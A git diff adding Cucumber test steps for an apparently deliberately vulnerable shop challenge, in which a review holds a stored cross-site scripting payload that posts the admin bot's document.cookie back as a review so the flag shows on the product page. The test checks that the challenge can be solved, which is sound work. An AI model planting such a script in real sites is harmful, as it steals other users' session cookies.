@@ -2,6 +2,7 @@ const assert = require('node:assert/strict');
 const path = require('path');
 const { Given, When, Then } = require('@cucumber/cucumber');
 const { flagIn } = require('../../test/helpers/client');
+const { startBot } = require('../../bot/admin-bot');
 const flag = require('../../config/flags');
 
 // Gherkin strings cannot easily hold the temp folder of the flag file: {flag_dir} stands for it.
@@ -80,6 +81,35 @@ Then('the page status is {int}', function (status) {
 
 Then('the loyalty cookie holds the flag of challenge {int}', function (id) {
   assert.equal(decodeURIComponent(this.client.cookies.get('cm_loyalty') || ''), flag(id));
+});
+
+When('I post a review on product {int} that exfiltrates the admin cookie', async function (productId) {
+  const payload = `<script>fetch('/products/${productId}/reviews',{method:'POST',`
+    + "headers:{'Content-Type':'application/x-www-form-urlencoded'},"
+    + "body:'rating=5&comment='+encodeURIComponent(document.cookie)})</script>";
+  await this.client.post(`/products/${productId}/reviews`, { rating: '5', comment: payload });
+});
+
+When('I post the review {string} on product {int}', async function (comment, productId) {
+  await this.client.post(`/products/${productId}/reviews`, { rating: '5', comment });
+});
+
+When('the admin bot reads the new reviews', async function () {
+  const bot = startBot({ baseUrl: this.shop.url, intervalMs: 10000000 });
+  await new Promise((r) => setTimeout(r, 300));
+  await bot.tick();
+  await new Promise((r) => setTimeout(r, 500));
+  bot.stop();
+});
+
+Then('product {int} shows the flag of challenge {int}', async function (productId, id) {
+  const page = (await this.client.get(`/products/${productId}`)).text;
+  assert.ok(page.includes(flag(id)), `flag ${id} not found on product ${productId}`);
+});
+
+Then('product {int} shows {string}', async function (productId, text) {
+  const page = (await this.client.get(`/products/${productId}`)).text;
+  assert.ok(page.includes(text), `"${text}" not found on product ${productId}`);
 });
 
 Then('the scoreboard shows {string}', async function (text) {
